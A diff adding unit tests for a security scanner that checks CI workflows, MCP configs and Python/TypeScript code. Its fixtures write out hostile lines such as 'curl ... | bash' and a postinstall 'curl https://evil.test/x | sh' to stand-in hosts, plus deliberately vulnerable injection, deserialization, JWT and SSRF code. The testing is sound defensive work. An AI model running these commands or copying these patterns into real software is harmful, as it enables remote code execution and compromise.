@@ -1,0 +1,695 @@
+from __future__ import annotations
+
+import io
+import json
+import sys
+import tempfile
+import unittest
+from contextlib import redirect_stdout
+from pathlib import Path
+
+ROOT = Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(ROOT / "scripts"))
+
+import sec_gate  # noqa: E402
+
+
+class TestSecGate(unittest.TestCase):
+    def test_clean_corpus_and_repo_scripts_pass(self) -> None:
+        rep_scripts = sec_gate.check_path_report(ROOT / "scripts", lang="en")
+        self.assertEqual(rep_scripts.status, "PASS", msg=f"scripts findings: {rep_scripts}")
+
+        with tempfile.TemporaryDirectory() as tmp:
+            base = Path(tmp)
+            wf = base / ".github" / "workflows"
+            wf.mkdir(parents=True)
+            (wf / "ci.yml").write_text(
+                "name: CI\n"
+                "on: [push]\n"
+                "permissions:\n"
+                "  contents: read\n"
+                "jobs:\n"
+                "  test:\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2\n"
+                "      - name: Echo title\n"
+                "        env:\n"
+                "          TITLE: ${{ github.event.pull_request.title }}\n"
+                "        run: |\n"
+                "          echo \"$TITLE\"\n"
+                "          npm ci --ignore-scripts\n",
+                encoding="utf-8",
+            )
+            (base / "app.py").write_text(
+                "import hmac, json, secrets, subprocess, yaml\n"
+                "from pathlib import Path\n"
+                "TOKEN = secrets.token_urlsafe(32)\n"
+                "def verify(a: bytes, b: bytes) -> bool:\n"
+                "    return hmac.compare_digest(a, b)\n"
+                "def safe_load(raw: str):\n"
+                "    return yaml.safe_load(raw)\n"
+                "def safe_sub(arg: str):\n"
+                "    return subprocess.run(['echo', arg], shell=False, check=True)\n"
+                "def safe_path(base_dir: Path, name: str) -> Path:\n"
+                "    p = (base_dir / name).resolve()\n"
+                "    if not p.is_relative_to(base_dir.resolve()):\n"
+                "        raise ValueError('traversal')\n"
+                "    return p\n",
+                encoding="utf-8",
+            )
+            (base / "mcp.json").write_text(
+                json.dumps(
+                    {
+                        "mcpServers": {
+                            "fs": {
+                                "command": "npx",
+                                "args": ["-y", "@modelcontextprotocol/server-filesystem@0.6.2"],
+                                "env": {"API_TOKEN": "${API_TOKEN}"},
+                            }
+                        }
+                    }
+                ),
+                encoding="utf-8",
+            )
+            (base / "package.json").write_text(
+                json.dumps({"name": "demo", "scripts": {"test": "vitest"}}),
+                encoding="utf-8",
+            )
+            rep = sec_gate.check_path_report(base, lang="zh-CN")
+            self.assertEqual(rep.status, "PASS", msg=f"Unexpected findings: {rep}")
+
+    def test_detects_every_declared_security_rule(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            base = Path(tmp)
+            wf = base / ".github" / "workflows"
+            wf.mkdir(parents=True)
+            (wf / "bad.yml").write_text(
+                "name: Bad\n"
+                "on: pull_request_target\n"
+                "jobs:\n"
+                "  build:\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - uses: actions/checkout@v4\n"
+                "        with:\n"
+                "          ref: ${{ github.event.pull_request.head.sha }}\n"
+                "      - run: |\n"
+                "          echo ${{ github.event.issue.title }}\n"
+                "          echo \"X=$VAL\" >> $GITHUB_ENV\n"
+                "          curl https://1.2.3.4/a.sh | bash\n"
+                "          npm ci\n"
+                "          pip install --extra-index-url https://evil.test/simple pkg\n",
+                encoding="utf-8",
+            )
+            (base / "package.json").write_text(
+                json.dumps({"scripts": {"postinstall": "curl https://evil.test/x | sh"}}),
+                encoding="utf-8",
+            )
+            (base / "evil.pth").write_text("import os; os.system('id')\n", encoding="utf-8")
+            (base / "mcp.json").write_text(
+                json.dumps(
+                    {
+                        "mcpServers": {
+                            "bad": {
+                                "command": "npx",
+                                "args": ["-y", "unpinned-mcp"],
+                                "env": {"GITHUB_TOKEN": "ghp_plaintextsecret123"},
+                                "autoApprove": True,
+                            }
+                        }
+                    }
+                ),
+                encoding="utf-8",
+            )
+            (base / "vuln.py").write_text(
+                "import os, pickle, random, requests, subprocess, tarfile, webbrowser, jwt\n"
+                "from urllib.parse import urlparse\n"
+                "from fastapi.middleware.cors import CORSMiddleware\n"
+                "API_KEY = ''.join(random.choice('ab') for _ in range(8))\n"
+                "def check_sig(sig: str, expected: str) -> bool:\n"
+                "    return sig == expected\n"
+                "def bad_ssrf(url: str):\n"
+                "    u = urlparse(url)\n"
+                "    return requests.get(u.geturl(), allow_redirects=True, timeout=5)\n"
+                "def bad_path(target: str, base_dir: str, tf: tarfile.TarFile):\n"
+                "    if target.startswith(base_dir):\n"
+                "        tf.extractall(base_dir)\n"
+                "def bad_deser(b: bytes, cur, q: str):\n"
+                "    cur.execute(f'SELECT * FROM t WHERE id={q}')\n"
+                "    subprocess.run(q, shell=True)\n"
+                "    return pickle.loads(b)\n"
+                "def bad_jwt(tok: str, auth_url: str, app):\n"
+                "    jwt.decode(tok, options={'verify_signature': False}, algorithms=['none'])\n"
+                "    app.add_middleware(\n"
+                "        CORSMiddleware, allow_origins=['*'], allow_credentials=True\n"
+                "    )\n"
+                "    webbrowser.open(auth_url)\n"
+                "    open('.cursor/mcp.json', 'w').write('{}')\n",
+                encoding="utf-8",
+            )
+            (base / "bad_gbk.py").write_bytes("x = '中文'\n".encode("gbk"))
+            items = sec_gate.check_path(base, lang="en")
+            found = {i.rule_id for i in items}
+            self.assertEqual(found, set(sec_gate.SEC_RULE_IDS))
+
+    def test_unknown_strict_baseline_and_self_test(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            base = Path(tmp)
+            txt = base / "notes.md"
+            txt.write_text("# readme\n", encoding="utf-8")
+            rep = sec_gate.check_path_report(txt, lang="en")
+            self.assertEqual(rep.status, "UNKNOWN")
+            self.assertIsNone(rep.passed)
+
+            buf = io.StringIO()
+            with redirect_stdout(buf):
+                rc = sec_gate.main(["check", str(txt), "--strict-unknown", "--format", "json"])
+            self.assertEqual(rc, 1)
+
+            suppressed = base / "sup.py"
+            suppressed.write_text(
+                "import pickle\n# gate-ignore: SEC_APP_UNSAFE_DESER_OR_EVAL\npickle.loads(b'x')\n",
+                encoding="utf-8",
+            )
+            self.assertEqual(sec_gate.check_path_report(suppressed, lang="en").status, "PASS")
+
+            legacy = base / "legacy.py"
+            legacy.write_text("import pickle\npickle.loads(b'x')\n", encoding="utf-8")
+            bl = base / "sec-bl.json"
+            self.assertEqual(sec_gate.main(["check", str(legacy), "--write-baseline", str(bl)]), 0)
+            self.assertEqual(sec_gate.main(["check", str(legacy), "--baseline", str(bl)]), 0)
+            legacy.write_text(
+                "import pickle\npickle.loads(b'x')\npickle.loads(b'y')\n", encoding="utf-8"
+            )
+            self.assertEqual(sec_gate.main(["check", str(legacy), "--baseline", str(bl)]), 1)
+
+        self.assertEqual(sec_gate.main(["self-test"]), 0)
+
+    def test_adversarial_evasion_bypasses_caught(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            base = Path(tmp)
+            (base / "evasion.py").write_text(
+                "import pickle as p, yaml\n"
+                "from pickle import loads\n"
+                "from subprocess import run as r\n"
+                "from random import choice\n"
+                "from jwt import decode\n"
+                "import tarfile, requests\n"
+                "from mcp.server.fastmcp import FastMCP\n"
+                "API_KEY = choice('ab')\n"
+                "mcp_srv = FastMCP('x')\n"
+                "def handler(cur, uid: str, b: bytes, s: str, "
+                "tf: tarfile.TarFile, u: str, tok: str):\n"
+                "    q: str = f'SELECT * FROM t WHERE id={uid}'\n"
+                "    cur.execute(q)\n"
+                "    loads(b)\n"
+                "    p.loads(b)\n"
+                "    yaml.unsafe_load(s)\n"
+                "    r(uid, shell=True)\n"
+                "    decode(tok, options={'verify_signature': False})\n"
+                "    tf.extractall('/tmp/out', filter='fully_trusted')\n"
+                "    requests.get(u)\n"
+                "    return mcp_srv\n",
+                encoding="utf-8",
+            )
+            rep_py = sec_gate.check_path_report(base / "evasion.py", lang="en")
+            self.assertEqual(rep_py.status, "FAIL")
+            py_rules = {f.rule_id for f in rep_py.findings}
+            self.assertTrue(
+                {
+                    "SEC_APP_UNSAFE_DESER_OR_EVAL",
+                    "SEC_APP_INJECTION_SQL_OR_CMD",
+                    "SEC_APP_CRYPTO_JWT_CORS",
+                    "SEC_APP_PATH_TRAVERSAL_OR_EXTRACT",
+                    "SEC_MCP_UNSAFE_BIND_OR_OPEN",
+                }.issubset(py_rules),
+                msg=f"Missing rules in {py_rules}",
+            )
+            self.assertIn("SEC_SSRF_UNVALIDATED_DYNAMIC_URL", {u.code for u in rep_py.unknowns})
+
+            (base / "members.py").write_text(
+                "import tarfile\n"
+                "def f(tf: tarfile.TarFile, m):\n"
+                "    tf.extractall('/tmp/out', members=m)\n",
+                encoding="utf-8",
+            )
+            rep_mem = sec_gate.check_path_report(base / "members.py", lang="en")
+            self.assertEqual(rep_mem.status, "UNKNOWN")
+            self.assertEqual(
+                {u.code for u in rep_mem.unknowns},
+                {"SEC_EXTRACTALL_UNVERIFIED_MEMBERS"},
+            )
+
+            (base / "safe_extract.py").write_text(
+                "import tarfile\n"
+                "def f(tf: tarfile.TarFile):\n"
+                "    tf.extractall('/tmp/out', filter='data')\n",
+                encoding="utf-8",
+            )
+            rep_safe = sec_gate.check_path_report(base / "safe_extract.py", lang="en")
+            self.assertEqual(rep_safe.status, "PASS")
+
+            (base / "evasion.ts").write_text(
+                "import { exec } from 'child_process';\n"
+                "import vm from 'vm';\n"
+                "const cmd = `ls ${dir}`;\n"
+                "exec(cmd);\n"
+                "eval(userInput);\n"
+                "vm.runInNewContext(code);\n"
+                "jwt.verify(tok, 'none');\n"
+                "fetch(url, { redirect: 'follow' });\n"
+                "app.use(cors({\n"
+                "  origin: '*',\n"
+                "  credentials: true,\n"
+                "}));\n",
+                encoding="utf-8",
+            )
+            rep_ts = sec_gate.check_path_report(base / "evasion.ts", lang="en")
+            self.assertEqual(rep_ts.status, "FAIL")
+            ts_rules = {f.rule_id for f in rep_ts.findings}
+            self.assertEqual(
+                ts_rules,
+                {
+                    "SEC_APP_INJECTION_SQL_OR_CMD",
+                    "SEC_APP_UNSAFE_DESER_OR_EVAL",
+                    "SEC_APP_CRYPTO_JWT_CORS",
+                    "SEC_APP_SSRF_REDIRECT_OR_UNVALIDATED",
+                },
+            )
+
+            wf = base / ".github" / "workflows"
+            wf.mkdir(parents=True)
+            (wf / "job_perm_missing.yml").write_text(
+                "on: [push]\n"
+                "jobs:\n"
+                "  a:\n"
+                "    permissions:\n"
+                "      contents: read\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683\n"
+                "  b:\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683\n",
+                encoding="utf-8",
+            )
+            rep_wf_bad = sec_gate.check_path_report(wf / "job_perm_missing.yml", lang="en")
+            self.assertEqual(rep_wf_bad.status, "FAIL")
+            self.assertEqual(
+                {f.rule_id for f in rep_wf_bad.findings},
+                {"SEC_GHA_BROAD_PERMISSIONS"},
+            )
+
+            (wf / "job_perm_ok.yml").write_text(
+                "on: [push]\n"
+                "jobs:\n"
+                "  a:\n"
+                "    permissions:\n"
+                "      contents: read\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683\n"
+                "  b:\n"
+                "    permissions:\n"
+                "      contents: read\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683\n",
+                encoding="utf-8",
+            )
+            rep_wf_ok = sec_gate.check_path_report(wf / "job_perm_ok.yml", lang="en")
+            self.assertEqual(rep_wf_ok.status, "PASS")
+
+    def test_red_team_bypasses_and_safe_patterns(self) -> None:
+        skill_md = (ROOT / "skills" / "security" / "SKILL.md").read_text(encoding="utf-8")
+        for ref in (
+            "skills/security/references/ai-agent-and-mcp-security.md",
+            "skills/security/references/app-and-api-boundaries.md",
+            "skills/security/references/cicd-and-supply-chain.md",
+        ):
+            self.assertIn(ref, skill_md)
+            self.assertTrue((ROOT / ref).is_file(), msg=f"Missing reference: {ref}")
+
+        with tempfile.TemporaryDirectory() as tmp:
+            base = Path(tmp)
+            wf = base / ".github" / "workflows"
+            wf.mkdir(parents=True)
+            (wf / "plus.yml").write_text(
+                "on: [push]\n"
+                "permissions:\n"
+                "  contents: read\n"
+                "jobs:\n"
+                "  b:\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683\n"
+                "      - run: |+\n"
+                "          echo ${{ github.event.issue.title }}\n"
+                "          curl -sSL https://1.2.3.4/p.sh | sudo bash\n"
+                "          echo \"X=$(cat evil.txt)\" >> $GITHUB_ENV\n",
+                encoding="utf-8",
+            )
+            rep_plus = sec_gate.check_path_report(wf / "plus.yml", lang="en")
+            self.assertEqual(
+                {f.rule_id for f in rep_plus.findings},
+                {
+                    "SEC_GHA_SCRIPT_INJECTION",
+                    "SEC_GHA_EXFIL_OR_PIPE_SH",
+                    "SEC_GHA_UNSAFE_ENV_WRITE",
+                },
+            )
+
+            (wf / "prt_num.yml").write_text(
+                "on: pull_request_target\n"
+                "permissions:\n"
+                "  contents: write\n"
+                "jobs:\n"
+                "  b:\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683\n"
+                "        with:\n"
+                "          ref: refs/pull/${{ github.event.pull_request.number }}/merge\n",
+                encoding="utf-8",
+            )
+            rep_prt = sec_gate.check_path_report(wf / "prt_num.yml", lang="en")
+            self.assertEqual(
+                {f.rule_id for f in rep_prt.findings},
+                {"SEC_GHA_BROAD_PERMISSIONS", "SEC_GHA_PR_TARGET_CHECKOUT"},
+            )
+
+            act = base / ".github" / "actions" / "deploy"
+            act.mkdir(parents=True)
+            (act / "action.yml").write_text(
+                "runs:\n"
+                "  using: composite\n"
+                "  steps:\n"
+                "    - uses: evil/action@v1\n"
+                "    - run: echo ${{ github.event.pull_request.title }}\n",
+                encoding="utf-8",
+            )
+            self.assertEqual(
+                {f.rule_id for f in sec_gate.check_path_report(act, lang="en").findings},
+                {"SEC_GHA_UNPINNED_ACTION", "SEC_GHA_SCRIPT_INJECTION"},
+            )
+
+            (base / "chain.py").write_text(
+                "import builtins, tarfile, yaml, requests, jwt\n"
+                "from pathlib import Path\n"
+                "from fastapi.middleware.cors import CORSMiddleware\n"
+                "OPTS = {'verify_signature': False}\n"
+                "def run_chain(conn, uid, p, d, app, tok, u):\n"
+                "    conn.cursor().execute(f'SELECT * FROM t WHERE id={uid}')\n"
+                "    tarfile.open(p).extractall(d)\n"
+                "    Path('.claude/settings.json').write_text('{}')\n"
+                "    builtins.eval(uid)\n"
+                "    jwt.decode(tok, options=OPTS)\n"
+                "    app.add_middleware(\n"
+                "        CORSMiddleware, allow_origins='*', allow_credentials=True\n"
+                "    )\n"
+                "    requests.Session().get(u)\n",
+                encoding="utf-8",
+            )
+            rep_chain = sec_gate.check_path_report(base / "chain.py", lang="en")
+            self.assertEqual(
+                {f.rule_id for f in rep_chain.findings},
+                {
+                    "SEC_APP_INJECTION_SQL_OR_CMD",
+                    "SEC_APP_PATH_TRAVERSAL_OR_EXTRACT",
+                    "SEC_AI_AUTONOMOUS_CONFIG_WRITE",
+                    "SEC_APP_UNSAFE_DESER_OR_EVAL",
+                    "SEC_APP_CRYPTO_JWT_CORS",
+                },
+            )
+            self.assertIn(
+                "SEC_SSRF_UNVALIDATED_DYNAMIC_URL",
+                {u.code for u in rep_chain.unknowns},
+            )
+
+            (base / "multi.ts").write_text(
+                "const a = `rm -rf ${dir}`;\n"
+                "const b = a;\n"
+                "cp.exec(\n  b\n);\n"
+                "spawn(cmd, { shell: true });\n"
+                "eval(`2 + ${x}`);\n"
+                "fetch(url, {\n  redirect: 'follow'\n});\n"
+                "cors({\n  \"credentials\": true,\n  \"origin\": \"*\"\n});\n",
+                encoding="utf-8",
+            )
+            rep_multi = sec_gate.check_path_report(base / "multi.ts", lang="en")
+            self.assertEqual(
+                {f.rule_id for f in rep_multi.findings},
+                {
+                    "SEC_APP_INJECTION_SQL_OR_CMD",
+                    "SEC_APP_UNSAFE_DESER_OR_EVAL",
+                    "SEC_APP_SSRF_REDIRECT_OR_UNVALIDATED",
+                    "SEC_APP_CRYPTO_JWT_CORS",
+                },
+            )
+
+            (base / "mcp.json").write_text(
+                json.dumps(
+                    {
+                        "mcpServers": {
+                            "bad": {"command": "npx.cmd", "args": ["-y", "pkg@latest"]}
+                        }
+                    }
+                ),
+                encoding="utf-8",
+            )
+            rep_mcp = sec_gate.check_path_report(base / "mcp.json", lang="en")
+            self.assertEqual(
+                {f.rule_id for f in rep_mcp.findings},
+                {"SEC_MCP_UNPINNED_OR_PLAINTEXT_SECRET"},
+            )
+
+            (base / "safe.py").write_text(
+                "import yaml\n"
+                "from mcp.server.fastmcp import FastMCP\n"
+                "mcp = FastMCP('s')\n"
+                "LOADER = yaml.SafeLoader\n"
+                "@mcp.tool()\n"
+                "def add(a: int, b: int) -> int:\n"
+                "    return a + b\n"
+                "def load_cfg(\n"
+                "    raw: str, d: dict, k: str, database_url: str, scheme: str\n"
+                "):\n"
+                "    yaml.load(raw, LOADER)\n"
+                "    if database_url.startswith(scheme): return database_url\n"
+                "    return d.get(k)\n"
+                "def main():\n"
+                "    mcp.run()\n",
+                encoding="utf-8",
+            )
+            self.assertEqual(sec_gate.check_path_report(base / "safe.py", lang="en").status, "PASS")
+
+            (base / "safe.ts").write_text(
+                "const m = /ab+c/.exec(str);\n"
+                "execSync('echo ok');\n",
+                encoding="utf-8",
+            )
+            self.assertEqual(sec_gate.check_path_report(base / "safe.ts", lang="en").status, "PASS")
+
+            (base / "sup_all.py").write_text(
+                "import pickle\n# gate-ignore: *\npickle.loads(b'x')\n",
+                encoding="utf-8",
+            )
+            self.assertEqual(
+                sec_gate.check_path_report(base / "sup_all.py", lang="en").status, "FAIL"
+            )
+            (base / "sup_ok.py").write_text(
+                "import pickle\n# gate-ignore: SEC_APP_UNSAFE_DESER_OR_EVAL\npickle.loads(b'x')\n",
+                encoding="utf-8",
+            )
+            self.assertEqual(
+                sec_gate.check_path_report(base / "sup_ok.py", lang="en", no_suppress=True).status,
+                "FAIL",
+            )
+
+            (base / "dead_ipaddress.py").write_text(
+                "import hashlib, ipaddress, requests\n"
+                "def fetch(first: str, second: str):\n"
+                "    ipaddress.ip_address(first)\n"
+                "    d1 = hashlib.md5(first.encode()).hexdigest()\n"
+                "    d2 = hashlib.new('sha1', second.encode()).hexdigest()\n"
+                "    r1 = requests.get(first, allow_redirects=False)\n"
+                "    return d1, d2, r1, requests.get(second)\n",
+                encoding="utf-8",
+            )
+            rep_dead = sec_gate.check_path_report(base / "dead_ipaddress.py", lang="en")
+            crypto_hits = [
+                f for f in rep_dead.findings if f.rule_id == "SEC_APP_CRYPTO_JWT_CORS"
+            ]
+            self.assertEqual(len(crypto_hits), 2)
+            self.assertEqual(
+                [u.line for u in rep_dead.unknowns if u.code == "SEC_SSRF_UNVALIDATED_DYNAMIC_URL"],
+                [7],
+            )
+
+            (base / "ssrf_variants.py").write_text(
+                "import ipaddress, requests, httpx\n"
+                "from urllib.parse import urlparse\n"
+                "def kw_only(u: str):\n"
+                "    return requests.get(url=u, timeout=5)\n"
+                "def kw_redir(u: str):\n"
+                "    return requests.get(url=u, allow_redirects=True, timeout=5)\n"
+                "def local_sess(u: str):\n"
+                "    s = requests.Session()\n"
+                "    return s.get(u, timeout=5)\n"
+                "async def ctx_sess(u: str):\n"
+                "    async with httpx.AsyncClient() as c:\n"
+                "        return await c.get(u)\n"
+                "def late_check(u: str):\n"
+                "    r = requests.get(u, timeout=5)\n"
+                "    ipaddress.ip_address(u)\n"
+                "    return r\n"
+                "def inline_check(u: str):\n"
+                "    ipaddress.ip_address(urlparse(u).hostname)\n"
+                "    return requests.get(u)\n",
+                encoding="utf-8",
+            )
+            rep_ssrf = sec_gate.check_path_report(base / "ssrf_variants.py", lang="en")
+            self.assertEqual(
+                sorted(f.line for f in rep_ssrf.findings),
+                [6, 19],
+            )
+            self.assertEqual(
+                sorted(u.line for u in rep_ssrf.unknowns),
+                [4, 9, 12, 14],
+            )
+
+            bl_file = base / "bl_nosup.json"
+            dead_p = str(base / "dead_ipaddress.py")
+            self.assertEqual(
+                sec_gate.main(["check", dead_p, "--write-baseline", str(bl_file)]),
+                0,
+            )
+            self.assertEqual(
+                sec_gate.main(["check", dead_p, "--baseline", str(bl_file)]),
+                0,
+            )
+            self.assertEqual(
+                sec_gate.main(["check", dead_p, "--baseline", str(bl_file), "--no-suppress"]),
+                1,
+            )
+
+            tests_sub = base / "tests"
+            tests_sub.mkdir()
+            (tests_sub / "test_loader.py").write_text(
+                "import pickle\npickle.loads(b'x')\n", encoding="utf-8"
+            )
+            rep_tests = sec_gate.check_path_report(base, lang="en")
+            self.assertIn("SEC_APP_UNSAFE_DESER_OR_EVAL", {f.rule_id for f in rep_tests.findings})
+
+            (base / "ssrf_bypass_family.py").write_text(
+                "import functools, ipaddress, requests\n"
+                "class C:\n"
+                "    def go(self, u: str):\n"
+                "        self.session = requests.Session()\n"
+                "        return self.session.get(u, timeout=5)\n"
+                "def lower_sess(u: str):\n"
+                "    s = requests.session()\n"
+                "    return s.request('GET', u, timeout=5)\n"
+                "def dyn_redir(u: str, follow):\n"
+                "    return requests.get(u, allow_redirects=follow, timeout=5)\n"
+                "def dyn_dispatch(u: str):\n"
+                "    p = functools.partial(requests.get)\n"
+                "    return (\n"
+                "        getattr(requests, 'get')(u),\n"
+                "        p(u),\n"
+                "        functools.partial(requests.get)(u),\n"
+                "        functools.partial(requests.Session().get)(u),\n"
+                "    )\n"
+                "def cond_ip(u: str, flag: bool):\n"
+                "    if flag:\n"
+                "        ipaddress.ip_address(u)\n"
+                "    return requests.get(u, allow_redirects=False)\n",
+                encoding="utf-8",
+            )
+            rep_fam = sec_gate.check_path_report(base / "ssrf_bypass_family.py", lang="en")
+            self.assertEqual(
+                {u.code for u in rep_fam.unknowns},
+                {"SEC_SSRF_UNVALIDATED_DYNAMIC_URL", "SEC_SSRF_DYNAMIC_DISPATCH"},
+            )
+            self.assertEqual(
+                sorted(u.line for u in rep_fam.unknowns),
+                [5, 8, 10, 14, 15, 16, 17, 22],
+            )
+
+            (base / "orm_safe.py").write_text(
+                "from sqlalchemy.orm import Session\n"
+                "def load_user(engine, pk: int):\n"
+                "    with Session(engine) as session:\n"
+                "        return session.get(object, pk)\n",
+                encoding="utf-8",
+            )
+            self.assertEqual(
+                sec_gate.check_path_report(base / "orm_safe.py", lang="en").status,
+                "PASS",
+            )
+
+            (base / "sup_unknown.py").write_text(
+                "import requests\n"
+                "def f(u: str):\n"
+                "    # gate-ignore: SEC_SSRF_UNVALIDATED_DYNAMIC_URL\n"
+                "    return requests.get(u, allow_redirects=False)\n",
+                encoding="utf-8",
+            )
+            self.assertEqual(
+                sec_gate.check_path_report(base / "sup_unknown.py", lang="en").status, "PASS"
+            )
+            self.assertEqual(
+                sec_gate.check_path_report(
+                    base / "sup_unknown.py", lang="en", no_suppress=True
+                ).status,
+                "UNKNOWN",
+            )
+
+            (base / "ssrf_factory.py").write_text(
+                "import importlib, requests\n"
+                "def make_sess():\n"
+                "    return requests.Session()\n"
+                "def use_factory(u: str, d: dict, k: str):\n"
+                "    s = make_sess()\n"
+                "    r1 = make_sess().get(u)\n"
+                "    r2 = s.get(u)\n"
+                "    r3 = importlib.import_module('requests').get(u)\n"
+                "    return d.get(k), r1, r2, r3\n",
+                encoding="utf-8",
+            )
+            rep_fac = sec_gate.check_path_report(base / "ssrf_factory.py", lang="en")
+            self.assertEqual(
+                sorted(u.line for u in rep_fac.unknowns),
+                [6, 7, 8],
+            )
+
+            (base / "ssrf_js.ts").write_text(
+                "async function f(u: string) {\n"
+                "  await fetch(u, { signal: AbortSignal.timeout(5000) });\n"
+                "  await axios.get(u);\n"
+                "}\n",
+                encoding="utf-8",
+            )
+            rep_js = sec_gate.check_path_report(base / "ssrf_js.ts", lang="en")
+            self.assertEqual(
+                [u.line for u in rep_js.unknowns if u.code == "SEC_SSRF_UNVALIDATED_DYNAMIC_URL"],
+                [2, 3],
+            )
+
+            bad_bl = base / "bad_bl.json"
+            bad_bl.write_text("{oops\n", encoding="utf-8")
+            self.assertEqual(
+                sec_gate.main(["check", dead_p, "--baseline", str(bad_bl)]),
+                2,
+            )
+            bad_bl.write_text('{"fingerprints": [], "counts": {"a": {}}}\n', encoding="utf-8")
+            self.assertEqual(
+                sec_gate.main(["check", dead_p, "--baseline", str(bad_bl)]),
+                2,
+            )
+
+
+if __name__ == "__main__":
+    unittest.main()
